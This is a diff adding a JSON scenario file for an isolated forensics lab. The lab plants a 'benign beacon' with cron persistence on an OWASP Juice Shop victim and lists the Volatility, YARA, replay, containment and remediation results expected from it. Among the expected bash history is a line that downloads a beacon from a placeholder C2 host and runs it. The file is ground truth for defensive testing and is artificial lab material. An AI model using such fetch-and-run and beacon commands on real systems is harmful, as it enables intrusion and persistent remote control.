@@ -1,0 +1,81 @@
+{
+  "scenario": "twin-controlled-v1",
+  "label": "controlled scenario — benign beacon, mock C2, never real malware",
+  "safety": {
+    "malware": "none — benign beacon only (scenario/beacon/beacon.c)",
+    "c2": "mock listener you run yourself (scenario/mock_c2/mock_c2.py)",
+    "network": "isolated lab network; no public ports; never run against third parties",
+    "dumps": "memory dumps stay off the pool, are never committed, and are encrypted at rest"
+  },
+  "victim": {
+    "image": "TODO(evidence): pin the vulnerable OSS app digest at Gate F (see scenario/vuln_app/README.md)",
+    "app": "OWASP Juice Shop (MIT) — vulnerable OSS app, pinned by digest",
+    "resources": "2 vCPU / 2 GiB / boot-only OCI machine",
+    "service_port": 3000
+  },
+  "beacon": {
+    "path": "/opt/beacon/beacon",
+    "sha256": "TODO(evidence): recorded in the acquisition/ledger entry after the Linux build",
+    "marker": "TWIN_BENIGN_BEACON_MARKER_7f3a9c",
+    "protocol": "TWIN-BENIGN-BEACON v1",
+    "c2_default": "10.64.0.50:4444",
+    "log": "/var/log/twin-beacon.log"
+  },
+  "persistence": {
+    "path": "/etc/cron.d/twin-beacon",
+    "content_sha256": "TODO(evidence): recorded after the fixture is installed in the victim"
+  },
+  "expected": {
+    "volatility": {
+      "banners": "Linux version 6.18.66 (virtax@virtax) — must match the rebuilt ISF",
+      "linux.pslist": [
+        "beacon process (/opt/beacon/beacon) present",
+        "victim app server process present"
+      ],
+      "linux.bash": [
+        "wget -qO /tmp/beacon http://<c2>/beacon",
+        "bash /tmp/persistence.sh",
+        "/opt/beacon/beacon --host <c2> --port 4444"
+      ],
+      "linux.sockstat": [
+        "TCP connection attempt from beacon pid toward <c2>:4444 (SYN_SENT/ESTABLISHED depending on egress)"
+      ],
+      "linux.malfind": [
+        "no injected code expected — the scenario uses a userland process, not shellcode; record the empty result honestly"
+      ]
+    },
+    "yara": {
+      "rule": "Twin_Benign_Beacon_Strings",
+      "min_hits": 1,
+      "matched_strings": ["TWIN_BENIGN_BEACON_MARKER_7f3a9c", "TWIN-BENIGN-BEACON v1"]
+    },
+    "replay": {
+      "R1_isolated_twin": "on the fresh twin network with --egress eth0=none; mock C2 is on another network; attempts fail (timeout)",
+      "R2_control_twin": "on the replay-open network with the mock C2 and --egress eth0=all; attempts answered (ACK logged)",
+      "R1b_same_network_probe": "on the replay-open network with --egress eth0=none; attempts STILL answered — egress rules are outbound-internet only and do not separate machines on the same network",
+      "conntrack": "inherited entries flushed (`conntrack -D -p tcp --state SYN_SENT`) or waited out (>= 2 min)"
+    },
+    "containment": {
+      "command": "vx machine egress <original> eth0 --none",
+      "curl_internet": "blocked/timeout",
+      "dns": "NXDOMAIN",
+      "original_http_health": 200,
+      "same_network_peer_reachable": true,
+      "note": "egress none does not isolate the machine from same-network peers; use unplug/network move for lateral isolation"
+    },
+    "remediation": {
+      "patch": "remove /opt/beacon/beacon + /etc/cron.d/twin-beacon and stop the beacon in a twin (never on the original)",
+      "probe_patched_fork": "fails (beacon process/file absent)",
+      "probe_unpatched_fork": "passes (beacon present)",
+      "original_untouched": true
+    }
+  },
+  "todo_evidence": [
+    "pinned vulnerable-app image digest and version",
+    "built beacon sha256 and size",
+    "Volatility 3 + YARA ground-truth match N/N runs with ISF hash",
+    "replay differential counts over N>=20 runs",
+    "containment check outputs and original-untouched proof",
+    "remediation probe outputs over N>=20 runs"
+  ]
+}
